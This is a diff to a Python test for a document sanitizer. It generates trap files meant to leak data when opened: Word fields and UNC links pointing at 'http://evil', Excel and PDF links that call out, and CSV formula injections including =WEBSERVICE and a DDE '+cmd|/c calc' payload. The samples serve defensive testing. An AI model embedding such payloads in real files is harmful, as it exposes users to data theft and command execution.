@@ -186,7 +186,7 @@ with zipfile.ZipFile(o + 'bombe.docx', 'w', zipfile.ZIP_DEFLATED) as z:
 
 
 def test_fuite_a_l_ouverture_du_fichier():
-    r = run(r"""
+    code = r"""
 import docx, openpyxl, zipfile, io
 from docx.oxml import OxmlElement
 from docx.oxml.ns import qn
@@ -199,6 +199,7 @@ def field(name, *parts):
     b = OxmlElement('w:fldChar'); b.set(qn('w:fldCharType'), 'begin'); run._r.append(b)
     for p in parts:
         t = OxmlElement('w:instrText'); t.text = p; run._r.append(t)
+    e = OxmlElement('w:fldChar'); e.set(qn('w:fldCharType'), 'end'); run._r.append(e)
     d.save(o + name)
 field('champ.docx', ' INCLUDEPIC', 'TURE "http://evil/x.png"')
 field('ok_lien.docx', ' HYPERLINK "http://a/link" ')
@@ -272,6 +273,28 @@ pdf('media.pdf', cle('/Subtype', NameObject('/RichMedia'))); pdf('xfa.pdf', cle(
 def flux(w):
     s = DecodedStreamObject(); s.set_data(b''); s[NameObject('/F')] = TextStringObject('http://evil'); w._root_object[NameObject('/Z')] = w._add_object(s)
 pdf('flux.pdf', flux)
+# Champs Word : nom fourni par un champ imbriqué, zones que Word ignore, liens.
+W = b'<w:r><w:fldChar w:fldCharType="%s"/></w:r>'
+deb, sep, fin = W % b'begin', W % b'separate', W % b'end'
+def txt(t): return b'<w:r><w:instrText>' + t + b'</w:instrText></w:r>'
+def corps(name, xml): patch('ok_lien.docx', name, 'word/document.xml', b'<w:body>', b'<w:body xmlns:mc="http://schemas.openxmlformats.org/markup-compatibility/2006" xmlns:z="urn:z"><w:p>' + xml + b'</w:p>')
+mal = txt(b'INCLUDEPICTURE "http://evil"')
+corps('imbrique.docx', deb + deb + txt(b'QUOTE INCLUDE') + fin + txt(b'PICTURE "http://evil"') + fin)
+corps('dedans.docx', deb + txt(b'IF 1 = 1 ') + deb + mal + fin + fin)
+corps('ignore.docx', deb + b'<z:a>' + txt(b'PAGE ') + b'</z:a>' + mal + fin)
+corps('autre_ns.docx', deb + b'<w:r><z:instrText>PAGE </z:instrText></w:r>' + mal + fin)
+corps('branche.docx', deb + b'<mc:AlternateContent><mc:Choice Requires="z">' + txt(b'PAGE ') + b'</mc:Choice><mc:Fallback>' + mal + b'</mc:Fallback></mc:AlternateContent>' + fin)
+corps('efface.docx', deb + b'<w:del>' + txt(b'PAGE ') + b'</w:del>' + mal + fin)
+corps('ouvert.docx', deb + mal)
+corps('lien_unc.docx', deb + txt(b'HYPERLINK "\\\\\\\\evil\\\\x"') + fin)
+corps('ok_champs.docx', deb + txt(b' IF ') + deb + txt(b' PAGE ') + sep + b'<w:r><w:t>1</w:t></w:r>' + fin + txt(b' = 1 "a" "b" ') + sep + fin + deb + txt(b' HYPERLINK \\l "_Toc1" ') + fin
+      + b'<mc:AlternateContent><mc:Choice Requires="z">' + deb + txt(b'PAGE') + fin + b'</mc:Choice><mc:Fallback>' + deb + txt(b'PAGE') + fin + b'</mc:Fallback></mc:AlternateContent>')
+patch('ok_hyper.docx', 'partage2.docx', R, b'http://evil/', b'/\\evil/')
+formula('indirect.xlsx', '=INDIRECT("ht"&"tp://evil")'); formula('lien_unc.xlsx', '=HYPERLINK("//evil/a","x")')
+formula('masque.xlsx', '=T[a"b]&INCONNU("x")&T[c"d]')
+formula('ok_formules.xlsx', '=IF(\'Feuille (1)\'!A1>0,_xlfn.XLOOKUP(A1,B:B,C:C,"Total (net)"),ROUND(PMT(A1/12,12,-B1),2))')
+def lien(u): return lambda w: w._root_object.update({NameObject('/Z'): DictionaryObject({NameObject('/URI'): TextStringObject(u)})})
+pdf('lien_unc.pdf', lien('\\\\evil\\x')); pdf('lien_file.pdf', lien('fi\nle://evil')); pdf('ok_lien.pdf', lien('https://example.org'))
 # Formules dans un CSV, y compris en français et avec un séparateur choisi.
 for name, text in {
     'f1.csv': 'a,b\n1,=WEBSERVICE("http://evil")\n', 'f2.csv': 'a;b\n1;=SERVICEWEB("http://evil")\n',
@@ -279,12 +302,14 @@ for name, text in {
     'f5.csv': "+cmd|'/c calc'!A0\n", 'f6.csv': 'a\t@SERVICEWEB("x")\n', 'f7.csv': "='\\\\evil\\[a.xlsx]S'!A1\n",
     'ok_nombres.csv': 'a,b\n-12.5,+33 6 00 00 00 00\nligne,"note (page 2), https://a"\n@nom,=\n',
 }.items(): open(o + name, 'w').write(text)
-""")
-    assert r["outcome"] == "ok", r["stderr"]
-    first = names(r)
-    assert all(n.startswith("ok_") for n in first) and len(first) == 7, (first, r["refused"])
-    # Aucun fichier piégé ne doit être écarté pour une autre raison.
-    assert not [f for f in r["refused"] if "plus de" in f["reason"] or "illisible" in f["reason"]], r["refused"]
+"""
+    # 10 fichiers au plus par exécution : les piégés d'abord, les témoins ensuite.
+    tri = "\nimport glob, os\nfor f in glob.glob(o + '*'):\n    if f.startswith(o + 'ok_') %s: os.remove(f)"
+    r, sains = run(code + tri % ""), run(code + tri % "is False")
+    assert (r["outcome"], sains["outcome"]) == ("ok", "ok"), r["stderr"]
+    assert names(r) == [], names(r)
+    assert len(names(sains)) == 10 and not sains["refused"], sains["refused"]
+    assert not [f for f in r["refused"] if "illisible" in f["reason"]], r["refused"]
     print(f"    ({len(r['refused'])} refus)", end="")
 
 
